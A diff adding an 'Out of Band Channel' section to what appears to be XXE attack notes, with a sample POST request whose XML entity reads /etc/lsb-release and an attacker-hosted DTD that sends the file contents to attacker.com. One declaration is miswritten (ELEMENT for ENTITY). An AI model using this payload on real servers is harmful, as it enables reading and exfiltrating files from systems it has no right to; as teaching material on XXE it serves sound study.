@@ -368,4 +368,28 @@ __Parameter.dtd on attacker's server__
 ```
 ![picture](direct.png)
 
-__<u>Evolved XXE Attacks -Out of Band Channel__
+__<u>Evolved XXE Attacks -Out of Band Channel</u>__
+
+All of the previuos trick is __in band channel__ which an attacker can send request with an XXE payload and get a response from the web application
+
+The __Out of Band Channel__ requires an attacker make additional or modify request to attacker's server to get target's content information 
+
+___Request___
+```PHP
+POST http://example.com/xml.php HTTP/1.1
+<!DOCTYPE data [
+    <!ELEMENT % file SYSTEM
+    "file:///etc/lsb-release">
+    <!ENTITY dtd SYSTEM
+    "http://attacker.com/evil.dtd">
+    %dtd;
+]>
+<data>
+    &send;
+</data>
+```
+___Attacker's DTD___
+```PHP
+<!ENTITY % all "<!ENTITY send SYSTEM 'http://attacker.com/?collect=%file;'>">
+%all;
+```
